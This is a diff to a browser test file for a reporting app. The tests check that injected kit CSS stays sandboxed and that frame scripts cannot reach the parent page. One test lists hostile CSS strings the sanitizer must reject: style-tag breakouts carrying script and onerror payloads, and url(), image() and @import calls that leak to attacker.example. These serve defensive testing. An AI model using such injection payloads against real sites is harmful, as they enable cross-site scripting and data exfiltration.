@@ -15,7 +15,7 @@ import { blockPlugin } from "./bridge";
 import { pageFilters } from "../../filters";
 import { brandQuery, parseBrand } from "../../../shell/brand";
 import { KIT, token } from "./look.fixture";
-import { lookHead, parseLook, type FrameLook } from "./look";
+import { kitHead, lookHead, parseLook, type FrameLook } from "./look";
 
 Reflect.set(globalThis, "IS_REACT_ACT_ENVIRONMENT", true);
 
@@ -142,6 +142,156 @@ it("writes the look with no script but the block's own and no external URL but t
           .trim(),
       })),
     ).toEqual({ origin: "null", surface: token("light", "--mb-surface") });
+    expect(outside).toEqual(pinned);
+  } finally {
+    mount.unmount();
+    await browser?.close();
+    await new Promise<void>((resolve, reject) =>
+      server.close((error) => {
+        if (error) reject(error);
+        else resolve();
+      }),
+    );
+  }
+}, 30_000);
+
+it("writes the kit block after the look, with no script but the block's own and no external URL but the pinned fonts, and its classes draw in the same sandbox", async () => {
+  const kit = readFileSync("../../packages/kit/kit.css", "utf8");
+  const pinned = KIT.fonts.map((font) => font.href);
+  const block = `document.body.innerHTML = '<button class="mb-button primary">Go</button><i style="background: var(--mb-accent)"></i>'; document.body.dataset.probe = 'passed';`;
+  const written = blockDefinition(block, KIT);
+  const parsed = new DOMParser().parseFromString(written, "text/html");
+  // The SPA's base, the look, then the kit: the core's kit.css byte for byte.
+  const styles = [...parsed.querySelectorAll("style")];
+  expect(styles).toHaveLength(3);
+  expect(styles[1]?.textContent).toBe(
+    lookHead(KIT).split("<style>")[1]?.split("</style>")[0],
+  );
+  expect(styles[2]?.textContent).toBe(`\n${kit}\n`);
+  expect(styles.every((style) => style.parentElement?.tagName === "HEAD")).toBe(
+    true,
+  );
+  const scripts = [...parsed.querySelectorAll("script")];
+  expect(scripts).toHaveLength(1);
+  expect(scripts[0]?.textContent).toContain(
+    JSON.stringify(block).replaceAll("<", "\\u003c"),
+  );
+  expect(scripts[0]?.getAttribute("src")).toBeNull();
+  expect([...parsed.querySelectorAll("link")].map((link) => link.href)).toEqual(
+    pinned,
+  );
+  for (const found of written.matchAll(/(?:https?:)?\/\/[^\s"'`)]+/gu))
+    expect(pinned).toContain(found[0]);
+  expect(written).not.toMatch(
+    /url\(|src\(|@import|@font-face|image\(|expression\(/iu,
+  );
+  // Without a look there is nothing for the kit to draw in, and no kit block.
+  expect(blockDefinition(block)).not.toContain(".mb-button");
+
+  // kitHead holds any text to the rule, so a changed kit.css that could end
+  // the style or load anything fails the block instead of reaching the frame.
+  for (const hostile of [
+    ".a{}</style><script>parent.postMessage('owned','*')</script>",
+    ".a{}</STYLE ><img src=x onerror=alert(1)>",
+    ".a{background:url(https://attacker.example/leak)}",
+    ".a{background:URL( 'https://attacker.example/leak' )}",
+    ".a{background:image('https://attacker.example/x')}",
+    ".a{background:image-set('https://attacker.example/x' 1x)}",
+    ".a{background:-webkit-image-set('https://attacker.example/x' 1x)}",
+    ".a{background:src('https://attacker.example/x')}",
+    "@import 'https://attacker.example/x.css';",
+    "@IMPORT 'x';",
+    "@font-face{font-family:x;src:local(x)}",
+    "@namespace x 'https://attacker.example/';",
+    "@ſupports (display:grid){.a{}}",
+    ".a{content:'\\3c/style\\3e'}",
+    ".a{width:expression(alert(1))}",
+  ])
+    expect(() => kitHead(hostile), hostile).toThrow();
+
+  const mount = mountReport(
+    document.body,
+    written,
+    {},
+    "light",
+    "Custom",
+    false,
+    DEFAULT_NUMBER_BRAND,
+    {
+      plugins: [
+        blockPlugin(
+          {
+            filters: pageFilters(
+              [],
+              {},
+              { today: "2026-12-07", weekStarts: "monday" },
+            ),
+            parameter: null,
+            width: "half",
+          },
+          [],
+          [],
+        ),
+      ],
+    },
+  );
+  const policy = reportPolicy();
+  const server = createServer((request, response) => {
+    response.setHeader("content-type", "text/html");
+    if (request.url === "/report-frame")
+      response.setHeader("content-security-policy", policy);
+    response.end("<!doctype html><title>Report</title><body></body>");
+  });
+  server.listen(0, "127.0.0.1");
+  await once(server, "listening");
+  const address = server.address();
+  if (address === null || typeof address === "string")
+    throw new Error("No test listener");
+  let browser: Browser | undefined;
+  try {
+    expect(mount.frame.getAttribute("sandbox")).toBe("allow-scripts");
+    browser = await chromium.launch();
+    const page = await browser.newPage();
+    const origin = `http://127.0.0.1:${String(address.port)}`;
+    const outside: string[] = [];
+    page.on("request", (request) => {
+      if (!request.url().startsWith(`${origin}/`)) outside.push(request.url());
+    });
+    await page.route("https://cdn.jsdelivr.net/**", (route) =>
+      route.fulfill({
+        contentType: "text/css",
+        headers: { "access-control-allow-origin": "*" },
+        body: "",
+      }),
+    );
+    await page.goto(`${origin}/report-frame`);
+    const attached = page.waitForEvent("frameattached");
+    await page.evaluate((source) => {
+      const frame = document.createElement("iframe");
+      frame.setAttribute("sandbox", "allow-scripts");
+      frame.srcdoc = source;
+      document.body.append(frame);
+    }, mount.frame.srcdoc);
+    const drawing = await attached;
+    await drawing.waitForFunction(
+      () => document.body.dataset.probe === "passed",
+    );
+    // The primary button fills with the accent: the kit's class draws there.
+    const drawn = await drawing.evaluate(() => {
+      const button = document.querySelector("button");
+      const accent = document.querySelector("i");
+      if (button === null || accent === null) throw new Error("Not drawn");
+      return {
+        origin: window.origin,
+        button: getComputedStyle(button).backgroundColor,
+        accent: getComputedStyle(accent).backgroundColor,
+        sheets: document.styleSheets.length,
+      };
+    });
+    expect(drawn.origin).toBe("null");
+    expect(drawn.button).toBe(drawn.accent);
+    // An opaque accent, not a transparent ground.
+    expect(drawn.button.startsWith("rgba")).toBe(false);
     expect(outside).toEqual(pinned);
   } finally {
     mount.unmount();
@@ -523,6 +673,107 @@ it("requires a real click before the frame may run a declared action", async () 
     );
     expect(issued).toEqual(["POST"]);
     expect(posted).toEqual(["POST"]);
+  } finally {
+    await browser?.close();
+    await vite.close();
+  }
+}, 30_000);
+
+it("draws a report and a custom block in a frame Chromium sandboxes to allow-scripts alone, which cannot reach the page", async () => {
+  // mb kit preview (stack/runner/src/metrics_book_runner/jobs/kit_preview.py)
+  // takes every element of the page's main frame by where it sits, and every
+  // console line of the main frame as the core's. That holds only while the
+  // project's own script runs in an opaque-origin frame that cannot write
+  // into the page or the host frame: allow-same-origin would let a report
+  // plant its text, or its console lines, where the core's are read.
+  const attempt = `document.body.dataset.probe = 'drawn';
+    for (const [name, reach] of [["parent", () => parent.document.body], ["top", () => top.document.body]]) {
+      try { reach().dataset.planted = "yes"; document.body.dataset[name] = "reached"; }
+      catch (error) { document.body.dataset[name] = error.name; }
+    }`;
+  const vite = await startTestVite({
+    name: "kit-preview-basis-test",
+    configureServer(server) {
+      server.middlewares.use((request, response, next) => {
+        const send = (html: string) => {
+          response.setHeader("content-type", "text/html");
+          void server
+            .transformIndexHtml(request.url ?? "/", html)
+            .then((transformed) => {
+              response.end(transformed);
+            }, next);
+        };
+        if (request.url === "/kit-basis") {
+          send(
+            `<!doctype html><body><iframe name="report" src="/kit-basis/report"></iframe><iframe name="block" src="/kit-basis/block"></iframe></body>`,
+          );
+        } else if (request.url?.startsWith("/kit-basis/")) {
+          const block = request.url.endsWith("/block");
+          send(`<!doctype html><body><script type="module">
+        import {mountReport} from "/src/reports/host.ts";
+        import {blockDefinition} from "/src/pages/blocks/custom/index.tsx";
+        import {blockPlugin} from "/src/pages/blocks/custom/bridge.ts";
+        const brand = ${JSON.stringify(DEFAULT_NUMBER_BRAND)};
+        const attempt = ${JSON.stringify(attempt)};
+        ${
+          block
+            ? `mountReport(document.body, blockDefinition(attempt), {}, "light", "Custom block", false, brand, {plugins:[blockPlugin({filters:{}, parameter:null, width:"full"}, [], [])]});`
+            : `mountReport(document.body, "<h1>Sample</h1><script>" + attempt + "</scr" + "ipt>", {}, "light", "Sample report", false, brand);`
+        }
+      </script>`);
+        } else next();
+      });
+    },
+  });
+  let browser: Browser | undefined;
+  try {
+    const launched = await chromium.launch();
+    browser = launched;
+    const { page } = await loadDespiteNetworkChanges(
+      () => launched.newPage(),
+      async (opened) => {
+        await opened.goto(`${vite.origin}/kit-basis`);
+        return "";
+      },
+    );
+    for (const host of ["report", "block"]) {
+      const hostFrame = page.frame({ name: host });
+      if (hostFrame === null) throw new Error(`No ${host} host frame`);
+      await hostFrame.waitForFunction(
+        () => document.querySelectorAll("iframe").length > 0,
+      );
+      // The tokens Chromium parsed on every frame the core created.
+      expect(
+        await hostFrame.evaluate(() =>
+          [...document.querySelectorAll("iframe")].map((frame) => [
+            ...frame.sandbox,
+          ]),
+        ),
+        host,
+      ).toEqual([["allow-scripts"]]);
+      const [project] = hostFrame.childFrames();
+      if (project === undefined) throw new Error(`No ${host} frame`);
+      await project.waitForFunction(() => document.body.dataset.top);
+      expect(
+        await project.evaluate(() => ({
+          probe: document.body.dataset.probe,
+          parent: document.body.dataset.parent,
+          top: document.body.dataset.top,
+          origin: window.origin,
+        })),
+        host,
+      ).toEqual({
+        probe: "drawn",
+        parent: "SecurityError",
+        top: "SecurityError",
+        origin: "null",
+      });
+      expect(
+        await hostFrame.evaluate(() => document.body.dataset.planted),
+        host,
+      ).toBeUndefined();
+    }
+    expect(await page.locator("body").getAttribute("data-planted")).toBeNull();
   } finally {
     await browser?.close();
     await vite.close();
